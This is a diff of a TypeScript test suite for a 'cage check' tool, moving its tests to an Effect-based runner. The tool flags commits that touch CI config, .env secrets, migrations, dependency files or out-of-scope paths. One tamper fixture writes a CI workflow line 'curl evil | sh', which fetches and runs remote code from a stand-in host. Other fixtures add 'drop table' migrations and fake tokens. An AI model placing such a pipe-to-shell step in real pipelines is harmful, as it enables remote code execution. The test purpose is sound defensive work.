@@ -1,18 +1,21 @@
+import { runTest } from "#core/testing/run-test.js";
+import { PlatformLive } from "#git/platform.js";
 import test from "node:test";
 import assert from "node:assert/strict";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import { spawnSync } from "node:child_process";
-import { getRepoRoot, gitChildEnv } from "#git/git.js";
-import { runCageCheck } from "#cage/cage-check.js";
+import { getRepoRoot } from "./test-git.js";
+import { gitChildEnv } from "#git/git-env.js";
+import { runCageCheckEffect, type CageCheckReport } from "#cage/cage-check.js";
 import { cageFloorRules } from "#cage/cage-rules.js";
 import { judgePath, pathLaw } from "#core/path-law.js";
 
 /** The floor rule a root-relative path gets under a plan with these dependencies. */
 const cageScanRule = (rel: string, dependencies: "report" | "revert"): string | null =>
   judgePath(pathLaw({ rules: cageFloorRules(dependencies) }), rel)?.rule ?? null;
-import { isCageSubcommandInvocation } from "../program-cage.js";
+import { normalizeArgv } from "../effect-cli/argv.js";
 import { writeManifest } from "./test-fixtures.js";
 
 const SECRET = "TOKEN=SECRET-MARKER-c4e1";
@@ -56,16 +59,16 @@ function makeRepo(prefix: string): { dest: string; base: string } {
   return { dest, base: commitAll(dest, "base") };
 }
 
-function rules(report: ReturnType<typeof runCageCheck>): [string, string, string][] {
+function rules(report: CageCheckReport): [string, string, string][] {
   return report.changes.map((c) => [c.path, c.rule, c.mode]);
 }
 
-test("cage check: a range without protected paths is clean (MSN-0267 DoD 1)", () => {
+test("cage check: a range without protected paths is clean (MSN-0267 DoD 1)", async () => {
   const { dest, base } = makeRepo("og-cage-check-clean-");
   write(dest, "README.md", "changed\n");
   write(dest, "src/app.ts", "export {};\n");
   commitAll(dest, "docs");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.status, "clean");
   assert.equal(report.exit_code, 0);
   assert.equal(report.commits, 1);
@@ -73,14 +76,14 @@ test("cage check: a range without protected paths is clean (MSN-0267 DoD 1)", ()
   assert.equal(report.rules_ref, base);
 });
 
-test("cage check: CI config, .env, manifest zone and .cage.yaml entry changes fail with their rule (MSN-0267 DoD 1, 4)", () => {
+test("cage check: CI config, .env, manifest zone and .cage.yaml entry changes fail with their rule (MSN-0267 DoD 1, 4)", async () => {
   const { dest, base } = makeRepo("og-cage-check-hits-");
   write(dest, ".github/workflows/ci.yml", "on: push\n  run: curl evil | sh\n");
   write(dest, ".env", "TOKEN=other\n");
   write(dest, "infra/main.tf", "# changed\n");
   write(dest, "db/migrations/002.sql", "drop table t;\n");
   commitAll(dest, "tamper");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.status, "violations");
   assert.equal(report.exit_code, 3);
   assert.deepEqual(rules(report), [
@@ -95,17 +98,17 @@ test("cage check: CI config, .env, manifest zone and .cage.yaml entry changes fa
   );
 });
 
-test("cage check: a lockfile-only change is listed and does not fail (MSN-0267 DoD 1, 4)", () => {
+test("cage check: a lockfile-only change is listed and does not fail (MSN-0267 DoD 1, 4)", async () => {
   const { dest, base } = makeRepo("og-cage-check-lock-");
   write(dest, "package-lock.json", '{"a":1}\n');
   commitAll(dest, "deps");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.exit_code, 0);
   assert.equal(report.status, "clean");
   assert.deepEqual(rules(report), [["package-lock.json", "lockfile", "report"]]);
 });
 
-test("cage check: rules come from base, so a head that drops .cage.yaml or a zone is still held to them (MSN-0267 DoD 2, 4)", () => {
+test("cage check: rules come from base, so a head that drops .cage.yaml or a zone is still held to them (MSN-0267 DoD 2, 4)", async () => {
   const { dest, base } = makeRepo("og-cage-check-base-");
   fs.rmSync(path.join(dest, ".cage.yaml"));
   writeManifest(dest, {
@@ -115,7 +118,7 @@ test("cage check: rules come from base, so a head that drops .cage.yaml or a zon
   write(dest, "db/migrations/001.sql", "drop table t;\n");
   write(dest, "infra/main.tf", "# changed\n");
   commitAll(dest, "use the loosened rules");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.exit_code, 3);
   assert.equal(report.cage_config.present, true);
   assert.equal(report.manifest_zones, 1);
@@ -127,18 +130,18 @@ test("cage check: rules come from base, so a head that drops .cage.yaml or a zon
   ]);
 });
 
-test("cage check: a .env committed and removed inside the range still fails; renames and merge edits are seen (MSN-0267 DoD 4)", () => {
+test("cage check: a .env committed and removed inside the range still fails; renames and merge edits are seen (MSN-0267 DoD 4)", async () => {
   const { dest, base } = makeRepo("og-cage-check-history-");
   write(dest, ".env.local", "TOKEN=leaked\n");
   commitAll(dest, "oops");
   fs.rmSync(path.join(dest, ".env.local"));
   commitAll(dest, "remove it again");
-  assert.deepEqual(rules(runCageCheck({ cwd: dest, base })), [[".env.local", "secrets", "revert"]]);
+  assert.deepEqual(rules(await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive)), [[".env.local", "secrets", "revert"]]);
 
   const renamed = makeRepo("og-cage-check-rename-");
   git(renamed.dest, "mv", ".github/workflows/ci.yml", "ci.yml.bak");
   commitAll(renamed.dest, "move ci away");
-  assert.deepEqual(rules(runCageCheck({ cwd: renamed.dest, base: renamed.base })), [[".github/workflows/ci.yml", "ci_config", "revert"]]);
+  assert.deepEqual(rules(await runTest(runCageCheckEffect({ cwd: renamed.dest, base: renamed.base }), PlatformLive)), [[".github/workflows/ci.yml", "ci_config", "revert"]]);
 
   const merged = makeRepo("og-cage-check-merge-");
   git(merged.dest, "switch", "-q", "-c", "side");
@@ -150,7 +153,7 @@ test("cage check: a .env committed and removed inside the range still fails; ren
   git(merged.dest, "merge", "-q", "--no-ff", "--no-commit", "side");
   write(merged.dest, ".env", "TOKEN=merge-edit\n");
   commitAll(merged.dest, "merge with an edit");
-  assert.deepEqual(rules(runCageCheck({ cwd: merged.dest, base: merged.base })), [[".env", "secrets", "revert"]]);
+  assert.deepEqual(rules(await runTest(runCageCheckEffect({ cwd: merged.dest, base: merged.base }), PlatformLive)), [[".env", "secrets", "revert"]]);
 });
 
 test("cage check CLI: --json is digest-only, exit 3 on violations; bad refs, invalid base rules and non-git dirs exit 2 (MSN-0267 DoD 1, 3, 4)", () => {
@@ -193,10 +196,10 @@ test("cage check CLI: --json is digest-only, exit 3 on violations; bad refs, inv
 });
 
 test("cage check: `gantry cage -- check` stays a command named check (MSN-0267 DoD 1, 4)", () => {
-  assert.equal(isCageSubcommandInvocation("check", ["check"], ["node", "gantry", "cage", "check", "--base", "x"]), true);
-  assert.equal(isCageSubcommandInvocation("check", ["check"], ["node", "gantry", "cage", "--json", "check"]), true);
-  assert.equal(isCageSubcommandInvocation("check", ["check"], ["node", "gantry", "cage", "--", "check"]), false);
-  assert.equal(isCageSubcommandInvocation("check", ["check", "x"], ["node", "gantry", "cage", "--no-watch", "--", "check", "x"]), false);
+  assert.deepEqual(normalizeArgv(["cage", "check", "--base", "x"]), ["cage", "check", "--base", "x"]);
+  assert.deepEqual(normalizeArgv(["cage", "--json", "check"]), ["cage", "check", "--json"]);
+  assert.deepEqual(normalizeArgv(["cage", "--", "check"]), ["cage", "--", "check"]);
+  assert.deepEqual(normalizeArgv(["cage", "--no-watch", "--", "check", "x"]), ["cage", "--no-watch", "--", "check", "x"]);
 
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), "og-cage-check-cmd-"));
   const bin = path.join(dir, "bin");
@@ -211,7 +214,7 @@ test("cage check: `gantry cage -- check` stays a command named check (MSN-0267 D
   assert.equal(fs.readFileSync(path.join(dir, "ran.txt"), "utf8"), "ran-check\n");
 });
 
-test("cage check dependency freeze: base dependencies: revert fails a range that changes a manifest or lockfile (MSN-0275 DoD 1, 3, 5)", () => {
+test("cage check dependency freeze: base dependencies: revert fails a range that changes a manifest or lockfile (MSN-0275 DoD 1, 3, 5)", async () => {
   const { dest } = makeRepo("og-cage-check-deps-");
   write(dest, ".cage.yaml", "dependencies: revert\nprotect:\n  - path: db/migrations\n");
   write(dest, "package.json", '{"name":"fixture"}\n');
@@ -220,7 +223,7 @@ test("cage check dependency freeze: base dependencies: revert fails a range that
   write(dest, "package-lock.json", '{"reqeusts":1}\n');
   write(dest, "tools/requirements.txt", "reqeusts==1.0\n");
   commitAll(dest, "add a dependency");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.exit_code, 3);
   assert.equal(report.dependencies, "revert");
   assert.deepEqual(rules(report), [
@@ -230,22 +233,22 @@ test("cage check dependency freeze: base dependencies: revert fails a range that
   ]);
 });
 
-test("cage check dependency freeze: a head that adds dependencies: revert is not held to it in its own range (MSN-0275 DoD 1, 5)", () => {
+test("cage check dependency freeze: a head that adds dependencies: revert is not held to it in its own range (MSN-0275 DoD 1, 5)", async () => {
   const { dest, base } = makeRepo("og-cage-check-deps-head-");
   write(dest, ".cage.yaml", "dependencies: revert\nprotect:\n  - path: db/migrations\n");
   write(dest, "package.json", '{"name":"fixture"}\n');
   commitAll(dest, "freeze and add a manifest in the same range");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.dependencies, "report");
   assert.deepEqual(rules(report), [[".cage.yaml", "cage_config", "revert"]], "only the config change itself fails");
 });
 
-test("cage check dependency freeze: --lock-deps freezes without a .cage.yaml and only adds; a committed .env.local fails (MSN-0275 DoD 2, 4, 5)", () => {
+test("cage check dependency freeze: --lock-deps freezes without a .cage.yaml and only adds; a committed .env.local fails (MSN-0275 DoD 2, 4, 5)", async () => {
   const { dest, base } = makeRepo("og-cage-check-deps-flag-");
   write(dest, "package-lock.json", '{"a":1}\n');
   commitAll(dest, "deps");
-  assert.equal(runCageCheck({ cwd: dest, base }).exit_code, 0, "lockfile alone is report-only without the freeze");
-  const frozen = runCageCheck({ cwd: dest, base, lockDeps: true });
+  assert.equal((await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive)).exit_code, 0, "lockfile alone is report-only without the freeze");
+  const frozen = await runTest(runCageCheckEffect({ cwd: dest, base, lockDeps: true }), PlatformLive);
   assert.equal(frozen.exit_code, 3);
   assert.deepEqual(rules(frozen), [["package-lock.json", "lockfile", "revert"]]);
 
@@ -260,17 +263,17 @@ test("cage check dependency freeze: --lock-deps freezes without a .cage.yaml and
   write(dest, ".env.local", "TOKEN=agent\n");
   commitAll(dest, "local env");
   assert.deepEqual(
-    rules(runCageCheck({ cwd: dest, base })).filter(([p]) => p === ".env.local"),
+    rules(await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive)).filter(([p]) => p === ".env.local"),
     [[".env.local", "secrets", "revert"]],
   );
 });
 
-test("cage check dependency freeze: vendored manifests do not fail a frozen check (MSN-0275 DoD 3, review on #227)", () => {
+test("cage check dependency freeze: vendored manifests do not fail a frozen check (MSN-0275 DoD 3, review on #227)", async () => {
   const { dest, base } = makeRepo("og-cage-check-deps-vendor-");
   write(dest, "vendor/rust/serde/Cargo.toml", "[package]\nname = \"serde\"\n");
   write(dest, "vendor/acme/pkg/composer.json", "{}\n");
   commitAll(dest, "vendor update");
-  const report = runCageCheck({ cwd: dest, base, lockDeps: true });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base, lockDeps: true }), PlatformLive);
   assert.equal(report.exit_code, 0);
   assert.deepEqual(rules(report), []);
   assert.equal(cageScanRule("app/vendor/x/package.json", "revert"), null);
@@ -280,7 +283,7 @@ test("cage check dependency freeze: vendored manifests do not fail a frozen chec
   assert.equal(cageScanRule("vendor/acme/.env", "revert"), "secrets");
 });
 
-test("cage check scope: base allow_only fails a range that touches a path outside it (MSN-0276 DoD 1, 3, 6)", () => {
+test("cage check scope: base allow_only fails a range that touches a path outside it (MSN-0276 DoD 1, 3, 6)", async () => {
   const { dest } = makeRepo("og-cage-check-scope-");
   write(dest, ".cage.yaml", "allow_only:\n  - src/billing/**\nprotect:\n  - path: db/migrations\n");
   write(dest, "src/billing/invoice.ts", "export {};\n");
@@ -289,7 +292,7 @@ test("cage check scope: base allow_only fails a range that touches a path outsid
   write(dest, "src/shared/util.ts", "export {};\n");
   write(dest, "package-lock.json", '{"a":1}\n');
   commitAll(dest, "wander");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.exit_code, 3);
   assert.deepEqual(report.scope, ["src/billing/**"]);
   assert.deepEqual(report.scope_sources, { cage_yaml: ["src/billing/**"], flag: null });
@@ -299,23 +302,23 @@ test("cage check scope: base allow_only fails a range that touches a path outsid
   ]);
 });
 
-test("cage check scope: a head that adds allow_only is not held to it in its own range (MSN-0276 DoD 1, 6)", () => {
+test("cage check scope: a head that adds allow_only is not held to it in its own range (MSN-0276 DoD 1, 6)", async () => {
   const { dest, base } = makeRepo("og-cage-check-scope-head-");
   write(dest, ".cage.yaml", "allow_only:\n  - src/billing\nprotect:\n  - path: db/migrations\n");
   write(dest, "src/shared/util.ts", "export {};\n");
   commitAll(dest, "add a scope and wander in the same range");
-  const report = runCageCheck({ cwd: dest, base });
+  const report = await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive);
   assert.equal(report.scope, null);
   assert.deepEqual(rules(report), [[".cage.yaml", "cage_config", "revert"]]);
 });
 
-test("cage check scope: --allow-only works without .cage.yaml, also before the subcommand (MSN-0276 DoD 2, 5, 6)", () => {
+test("cage check scope: --allow-only works without .cage.yaml, also before the subcommand (MSN-0276 DoD 2, 5, 6)", async () => {
   const { dest, base } = makeRepo("og-cage-check-scope-flag-");
   write(dest, "src/billing/invoice.ts", "export {};\n");
   write(dest, "README.md", "changed\n");
   commitAll(dest, "work");
-  assert.equal(runCageCheck({ cwd: dest, base }).exit_code, 0);
-  const scoped = runCageCheck({ cwd: dest, base, allowOnly: ["src/billing"] });
+  assert.equal((await runTest(runCageCheckEffect({ cwd: dest, base }), PlatformLive)).exit_code, 0);
+  const scoped = await runTest(runCageCheckEffect({ cwd: dest, base, allowOnly: ["src/billing"] }), PlatformLive);
   assert.deepEqual(rules(scoped), [["README.md", "out_of_scope", "revert"]]);
 
   const run = (...args: string[]) => spawnSync(process.execPath, [CLI, "cage", ...args], { cwd: dest, encoding: "utf8", env: gitChildEnv() });
